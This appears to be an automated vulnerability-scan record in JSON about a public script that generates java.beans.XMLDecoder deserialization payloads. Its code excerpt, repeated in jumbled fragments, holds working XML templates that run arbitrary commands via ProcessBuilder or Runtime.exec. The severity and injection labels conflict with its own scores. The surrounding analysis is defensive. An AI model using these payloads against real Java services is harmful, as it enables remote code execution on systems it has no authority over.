@@ -1,0 +1,68 @@
+{
+  "repo_name": "mhaskar/XMLDecoder-payload-generator",
+  "file_path": "XMLDecoder-payload-generator.py",
+  "vulnerability_type": "XML injection / improper output encoding",
+  "severity": "critical",
+  "confidence": 0.9,
+  "code_snippet": "    1: #!/usr/bin/python3\n    2: \n>>> 3: \n>>> 4: payload_template_processbuilder = '<?xml version=\"1.0\" encoding=\"UTF-8\"?> <java version=\"1.7.0_21\" class=\"java.beans.XMLDecoder\"> <void class=\"java.lang.ProcessBuilder\"> <array class=\"java.lang.String\" length=\"{0}\">Template</array> <void method=\"start\" id=\"process\"> </void> </void> </java>'\n    5: payload_template_runtime = '<?xml version=\"1.0\" encoding=\"UTF-8\"?> <java version=\"1.7.0_21\" class=\"java.beans.XMLDecoder\"> <object class=\"java.lang.Runtime\" method=\"getRuntime\"> <void method=\"exec\"> <array class=\"java.lang.String\" length=\"{0}\"> Template </array> </void> </object> </java>'\n    6: \n    7: \n    8: command = input(\"command >>\")\n    9: print(\"\\n\")\n    1: #!/usr/bin/python3\n    2: \n    3: \n    4: payload_template_processbuilder = '<?xml version=\"1.0\" encoding=\"UTF-8\"?> <java version=\"1.7.0_21\" class=\"java.beans.XMLDecoder\"> <void class=\"java.lang.ProcessBuilder\"> <array class=\"java.lang.String\" length=\"{0}\">Template</array> <void method=\"start\" id=\"process\"> </void> </void> </java>'\n    5: payload_template_runtime = '<?xml version=\"1.0\" encoding=\"UTF-8\"?> <java version=\"1.7.0_21\" class=\"java.beans.XMLDecoder\"> <object class=\"java.lang.Runtime\" method=\"getRuntime\"> <void method=\"exec\"> <array class=\"java.lang.String\" length=\"{0}\"> Template </array> </void> </object> </java>'\n>>> 6: \n    7: \n    8: command = input(\"command >>\")\n    9: print(\"\\n\")\n    10: print(\"1) ProcessBuilder\")\n    11: print(\"2) Runtime Exec\\n\")\n    5: payload_template_runtime = '<?xml version=\"1.0\" encoding=\"UTF-8\"?> <java version=\"1.7.0_21\" class=\"java.beans.XMLDecoder\"> <object class=\"java.lang.Runtime\" method=\"getRuntime\"> <void method=\"exec\"> <array class=\"java.lang.String\" length=\"{0}\"> Template </array> </void> </object> </java>'\n    6: \n    7: \n    8: command = input(\"command >>\")\n    9: print(\"\\n\")\n>>> 10: print(\"1) ProcessBuilder\")\n    11: print(\"2) Runtime Exec\\n\")\n    12: template = input(\"execution method (please choose 1 or 2) >> \")\n    13: \n    14: if template != \"1\" and template != \"2\":\n    15:     print(\"Wrong execution method\")\n    10: print(\"1) ProcessBuilder\")\n    11: print(\"2) Runtime Exec\\n\")\n    12: template = input(\"execution method (please choose 1 or 2) >> \")\n    13: \n    14: if template != \"1\" and template != \"2\":\n>>> 15:     print(\"Wrong execution method\")\n>>> 16: \n>>> 17: command_tokens = command.split()\n    18: command_length = len(command_tokens)\n    19: main_executable = command_tokens[0]\n    20: xml_arguments = []\n    21: index = 0\n    22: \n    25:     f = open(\"payload.xml\", \"w\")\n    26:     f.write(final_payload)\n    27:     f.close()\n    28:     print(\"[+] Your payload saved to payload.xml\")\n    29:     exit()\n>>> 30: \n>>> 31: \n>>> 32: for argument in command_tokens:\n>>> 33:     xml_argument = '<void index=\"{0}\"><string>{1}</string></void>'.format(index, argument)\n>>> 34:     xml_arguments.append(xml_argument)\n>>> 35:     index = index + 1\n    36: \n    37: final_xml_arguments = \"\".join(xml_arguments)\n    38: \n    39: if template == \"1\":\n    40:     payload = payload_template_processbuilder.replace(\"Template\", final_xml_arguments)\n    32: for argument in command_tokens:\n    33:     xml_argument = '<void index=\"{0}\"><string>{1}</string></void>'.format(index, argument)\n    34:     xml_arguments.append(xml_argument)\n    35:     index = index + 1\n    36: \n>>> 37: final_xml_arguments = \"\".join(xml_arguments)\n>>> 38: \n>>> 39: if template == \"1\":\n>>> 40:     payload = payload_template_processbuilder.replace(\"Template\", final_xml_arguments)\n>>> 41:     final_payload = payload.format(command_length)\n>>> 42:     save_payload(final_payload)\n>>> 43: \n>>> 44: elif template == \"2\":\n>>> 45:     payload = payload_template_runtime.replace(\"Template\", final_xml_arguments)\n    46:     final_payload = payload.format(command_length)\n    47:     save_payload(final_payload)\n    48: \n    17: command_tokens = command.split()\n    18: command_length = len(command_tokens)\n    19: main_executable = command_tokens[0]\n    20: xml_arguments = []\n    21: index = 0\n>>> 22: \n>>> 23: \n>>> 24: def save_payload(payload):\n>>> 25:     f = open(\"payload.xml\", \"w\")\n>>> 26:     f.write(final_payload)\n>>> 27:     f.close()\n    28:     print(\"[+] Your payload saved to payload.xml\")\n    29:     exit()\n    30: \n    31: \n    32: for argument in command_tokens:\n    18: command_length = len(command_tokens)\n    19: main_executable = command_tokens[0]\n    20: xml_arguments = []\n    21: index = 0\n    22: \n>>> 23: \n>>> 24: def save_payload(payload):\n>>> 25:     f = open(\"payload.xml\", \"w\")\n    26:     f.write(final_payload)\n    27:     f.close()\n    28:     print(\"[+] Your payload saved to payload.xml\")\n    29:     exit()\n    30: ",
+  "line_numbers": [
+    [
+      3,
+      4
+    ],
+    [
+      6,
+      6
+    ],
+    [
+      10,
+      10
+    ],
+    [
+      15,
+      17
+    ],
+    [
+      30,
+      35
+    ],
+    [
+      37,
+      45
+    ],
+    [
+      22,
+      27
+    ],
+    [
+      23,
+      25
+    ]
+  ],
+  "explanation": "This script accepts arbitrary user input (the 'command' string) and embeds it verbatim into XML templates that instantiate java.beans.XMLDecoder gadgets which call java.lang.ProcessBuilder.start() or java.lang.Runtime.exec(). If a target Java application deserializes the produced XML with XMLDecoder, the commands will execute on the JVM host (RCE). The data flow is: user input -> tokenized command strings -> injected into XML (no escaping or validation) -> written to payload.xml. Key problematic elements:\n\n- Dangerous gadget templates (lines 3 and 4): the templates explicitly build XML that triggers ProcessBuilder.start() or Runtime.exec() when XMLDecoder processes it. This is the underlying RCE vector.\n- Unsanitized input (lines 6, 15, 30-31, 38-45): command tokens are inserted directly into XML without escaping XML entities or validating/whitelisting commands, enabling XML injection and arbitrary command content being executed by the eventual XMLDecoder consumer.\n- Writing of exploit payload to disk (lines 22-27): file I/O done without context managers or error handling.\n- Logic bug in save_payload (lines 22-27 and 24): save_payload takes a payload argument but writes the outer-scope variable final_payload instead of using the provided parameter; this is fragile and could become an error if code is refactored.\n\nEven though this Python script does not itself execute the commands, it is a payload generator for a deserialization exploit and therefore can be used to cause remote code execution in any Java process that unsafely uses XMLDecoder to deserialize attacker-controlled XML. Additionally, lack of escaping may produce malformed XML or unintended content if the input contains XML control characters. There is no authentication/authorization, no input validation, no crypto, and no robust error handling.",
+  "remediation": [
+    "Do not use java.beans.XMLDecoder with untrusted input. Disable or remove XMLDecoder-based deserialization paths in Java applications. Prefer safe serialization/deserialization libraries or explicitly-typed parsers that do not instantiate arbitrary classes.",
+    "If building XML programmatically, always escape XML special characters (e.g. use xml.sax.saxutils.escape or an XML-building library) before inserting untrusted strings into XML content to prevent XML injection or malformed XML.",
+    "If the generator is intended for legitimate testing, require authentication and authorization and restrict usage to authorized operators; log and audit usage.",
+    "Implement strict whitelisting of allowed commands/arguments instead of accepting arbitrary input; validate and canonicalize inputs.",
+    "Fix the save_payload function to use the function parameter (use payload argument) and use a context manager for file operations (with open(..., 'w') as f:) and add try/except to handle I/O errors.",
+    "Avoid writing exploit payloads to predictable locations or make the output path configurable and validated to prevent path or overwrite risks.",
+    "Add robust error handling and avoid calling exit() unconditionally; return status codes and print safe error messages without disclosing sensitive info.",
+    "If you must deserialize XML in Java, enable secure parser features, use a deserialization allowlist (only permit known-safe classes), and run processes with the least privilege (restrict what those classes can do)."
+  ],
+  "discovered_at": "2025-08-29T10:58:32.491910",
+  "github_url": "https://github.com/mhaskar/XMLDecoder-payload-generator/blob/main/XMLDecoder-payload-generator.py",
+  "commit_sha": "e062da263af69d124121cd5bec7bf5ee564d18ac",
+  "is_externally_reachable": false,
+  "exploitability_score": 0.15,
+  "attack_vector": "local",
+  "entry_points": [
+    "stdin via input() (command = input(\"command >>\")) \u2014 interactive prompt or piped stdin",
+    "stdin via input() for template selection (template = input(...))",
+    "running the script locally (e.g., direct execution of the Python file)",
+    "feeding input by piping / redirection (echo \"...\" | python3 XMLDecoder-payload-generator.py)",
+    "importing the module and calling its top-level code (if run in a context where its input() calls read attacker-controlled input)"
+  ],
+  "exploitation_complexity": "low",
+  "cvss_score": 0.6696
+}
